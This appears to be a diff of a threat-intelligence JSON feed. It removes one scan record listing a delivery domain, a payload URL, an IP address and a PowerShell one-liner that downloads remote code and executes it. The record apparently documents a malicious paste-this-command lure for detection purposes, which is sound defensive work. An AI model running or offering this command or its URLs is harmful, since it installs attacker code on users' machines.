@@ -16501,24 +16501,5 @@
     ],
     "ReportId": "cmx4xwtx101rt0omlt2kxoc9j",
     "ScannedAt": "2026-12-01T16:57:30.819000+00:00"
-  },
-  {
-    "UrlDomain": "casos.acgeonline.org",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://codes-veri.beer/9d9852bdb5585567"
-    ],
-    "IP": [
-      "77.37.83.81"
-    ],
-    "Related": [],
-    "Payload": "irm 'codes-veri.beer/9d9852bdb5585567'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/9d9852bdb5585567"
-    ],
-    "ReportId": "cmx4sw78x019d0omlc5gfwn1x",
-    "ScannedAt": "2026-12-01T14:37:03.335000+00:00"
   }
 ]
